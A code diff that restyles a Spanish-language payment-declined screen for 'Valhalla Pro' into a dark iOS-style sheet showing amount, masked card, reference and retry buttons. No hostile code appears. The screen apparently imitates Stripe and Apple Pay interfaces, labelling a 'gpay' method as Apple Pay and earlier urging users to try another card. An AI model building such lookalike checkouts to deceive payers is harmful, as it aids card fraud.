-                <Lock className="h-3 w-3" /> Conexión cifrada · TLS 1.3
-              </p>
+          <div className="vh-sheet relative w-full max-w-[430px] overflow-hidden rounded-t-[20px] bg-[#1c1c1e] pb-[calc(14px+env(safe-area-inset-bottom))] shadow-[0_-8px_40px_rgba(0,0,0,0.5)]">
+            <div className="flex justify-center pt-[7px]">
+              <span className="h-[5px] w-[36px] rounded-full bg-[#3a3a3c]" />
             </div>
-          </div>
-        </div>
-      )}
 
-      {/* ---------- RECHAZADO ---------- */}
-      {step === "pay" && declined && (
-        <div className="fixed inset-0 z-50 overflow-y-auto bg-white font-[system-ui,-apple-system,'Segoe_UI',Roboto,Helvetica,Arial,sans-serif]">
-          <div className="relative mx-auto flex min-h-[100dvh] w-full max-w-[520px] flex-col px-6 pb-8 text-[#30313d]">
-            <button
-              type="button"
-              onClick={goBack}
-              aria-label="Volver"
-              className="mt-[max(10px,env(safe-area-inset-top))] flex h-9 w-9 items-center justify-center rounded-full text-[#30313d] transition-colors hover:bg-[#f6f6f9] active:bg-[#eeeef3]"
-            >
-              <ChevronLeft className="h-5 w-5" />
-            </button>
-
-            <div className="flex flex-col items-center pt-2 text-center">
-              <div className="relative flex h-[72px] w-[72px] items-center justify-center" style={{ animation: "vh-ring .4s cubic-bezier(.22,.9,.32,1.2) both" }}>
-                <span className="absolute inset-0 rounded-full bg-[#df1b41]/10" />
-                <span className="absolute inset-0 rounded-full border-[3px] border-[#f6dfe4]" />
-                <span className="absolute inset-[12px] flex items-center justify-center rounded-full bg-[#fdf3f5]">
-                  <X className="h-[22px] w-[22px] text-[#df1b41]" strokeWidth={3.2} />
-                </span>
+            <div className="px-5 pt-5 text-center">
+              <div className="mx-auto flex h-[54px] w-[54px] items-center justify-center rounded-full bg-[#ff9f0a]/12" style={{ animation: "vh-ring .32s cubic-bezier(.22,.9,.32,1.2) both" }}>
+                <TriangleAlert className="h-[27px] w-[27px] text-[#ff9f0a]" strokeWidth={2.4} />
               </div>
 
-              <h2 className="vh-in mt-6 text-[22px] font-bold tracking-[-0.02em] text-[#df1b41]" style={{ animationDelay: "60ms" }}>
-                Pago no completado
-              </h2>
-              <p className="vh-in mt-2 max-w-[300px] text-[14.5px] leading-relaxed text-[#6d6e78]" style={{ animationDelay: "120ms" }}>
-                Tu banco no autorizó el cargo. No se te ha cobrado nada.
+              <h2 className="vh-in mt-4 text-[19px] font-semibold tracking-[-0.015em] text-white">Pago incompleto</h2>
+              <p className="vh-in mx-auto mt-1.5 max-w-[290px] text-[13.5px] leading-[1.45] text-[#8e8e93]">
+                El pago no se completó. No se te ha cobrado nada.
               </p>
 
-              <div className="vh-in mt-6 w-full rounded-[12px] border border-[#e5e5e5] bg-[#fafafa] text-left" style={{ animationDelay: "180ms" }}>
-                <div className="flex items-center justify-between border-b border-[#ececec] px-4 py-2.5">
-                  <span className="text-[12.5px] text-[#8a8a8a]">Código de rechazo</span>
-                  <span className="font-mono text-[12.5px] font-medium text-[#30313d]">card_declined · 51</span>
+              <div className="vh-in mt-5 overflow-hidden rounded-[12px] bg-[#2c2c2e] text-left">
+                <div className="flex items-center justify-between border-b border-white/[0.06] px-4 py-[11px]">
+                  <span className="text-[13px] text-[#8e8e93]">Concepto</span>
+                  <span className="text-[13px] font-medium text-white">Valhalla Pro · {period.replace("por ", "")}</span>
                 </div>
-                <div className="flex items-center justify-between border-b border-[#ececec] px-4 py-2.5">
-                  <span className="text-[12.5px] text-[#8a8a8a]">Referencia</span>
-                  <span className="font-mono text-[12.5px] font-medium text-[#30313d]">{ref}</span>
+                <div className="flex items-center justify-between border-b border-white/[0.06] px-4 py-[11px]">
+                  <span className="text-[13px] text-[#8e8e93]">Importe</span>
+                  <span className="text-[13px] font-medium tabular-nums text-white">{amountDue}</span>
                 </div>
-                <div className="flex items-center justify-between px-4 py-2.5">
-                  <span className="text-[12.5px] text-[#8a8a8a]">Tarjeta</span>
-                  <span className="text-[12.5px] font-medium text-[#30313d]">
-                    {brand ? BRAND_TITLE[brand] : "—"} ···· {card.replace(/\s/g, "").slice(-4)}
+                <div className="flex items-center justify-between border-b border-white/[0.06] px-4 py-[11px]">
+                  <span className="text-[13px] text-[#8e8e93]">Método</span>
+                  <span className="text-[13px] font-medium text-white">
+                    {method === "gpay" ? "Apple Pay" : `${brand ? BRAND_TITLE[brand] : "Tarjeta"} ···· ${card.replace(/\s/g, "").slice(-4)}`}
                   </span>
                 </div>
+                <div className="flex items-center justify-between px-4 py-[11px]">
+                  <span className="text-[13px] text-[#8e8e93]">Referencia</span>
+                  <span className="font-mono text-[13px] text-white">{ref}</span>
+                </div>
               </div>
 
-              <div className="vh-in mt-5 w-full text-left" style={{ animationDelay: "240ms" }}>
-                <p className="text-[12.5px] font-semibold uppercase tracking-[0.04em] text-[#8a8a8a]">Motivos frecuentes</p>
+              <div className="vh-in mt-3 rounded-[12px] bg-[#2c2c2e] px-4 py-3 text-left">
+                <p className="text-[12px] font-semibold uppercase tracking-[0.04em] text-[#8e8e93]">Motivos frecuentes</p>
                 <ul className="mt-2 space-y-1.5">
                   {[
-                    "Datos de la tarjeta que no coinciden con el banco",
-                    "Compras por internet desactivadas en la tarjeta",
+                    "El banco no autorizó el cargo",
+                    "Compras por internet desactivadas",
                     "Límite diario o saldo insuficiente",
-                    "El banco pide confirmación en su app",
                   ].map((m) => (
-                    <li key={m} className="flex items-start gap-2 text-[13px] leading-snug text-[#6d6e78]">
-                      <span className="mt-[6px] h-1 w-1 shrink-0 rounded-full bg-[#c4c4cc]" />
+                    <li key={m} className="flex items-start gap-2 text-[13px] leading-snug text-[#c7c7cc]">
+                      <span className="mt-[6px] h-1 w-1 shrink-0 rounded-full bg-[#5a5a5e]" />
                       {m}
                     </li>
                   ))}
@@ -1676,20 +1675,21 @@ const Login = () => {
               <button
                 type="button"
                 onClick={retry}
-                className="mt-7 flex h-[50px] w-full items-center justify-center gap-2 rounded-[8px] bg-[#5b4ce0] text-[16.5px] font-medium text-white transition-all duration-150 hover:bg-[#4f42d0] active:scale-[0.995]"
+                className="mt-4 flex h-[50px] w-full items-center justify-center gap-2 rounded-[12px] bg-[#0a84ff] text-[17px] font-semibold text-white active:opacity-80"
               >
-                <RotateCcw className="h-4 w-4" /> Probar con otra tarjeta
+                <RotateCcw className="h-[17px] w-[17px]" strokeWidth={2.6} /> Reintentar
               </button>
+
               <button
                 type="button"
                 onClick={goBack}
-                className="mt-2.5 flex h-[46px] w-full items-center justify-center rounded-[8px] border border-[#e6e6e6] bg-white text-[15px] font-medium text-[#6d6e78] transition-colors hover:border-[#cfd5db] hover:text-[#30313d]"
+                className="mt-2 flex h-[48px] w-full items-center justify-center rounded-[12px] bg-[#2c2c2e] text-[16px] font-medium text-[#0a84ff] active:bg-[#3a3a3c]"
               >
-                Volver al inicio
+                Cancelar
               </button>
 
-              <p className="mt-5 text-[11px] leading-relaxed text-[#9b9ca6]">
-                Si el problema continúa, contacta a tu banco mencionando la referencia {ref}.
+              <p className="mt-3.5 text-[11.5px] leading-relaxed text-[#6d6d72]">
+                Si persiste, contacta a tu banco con la referencia {ref}.
               </p>
             </div>
           </div>
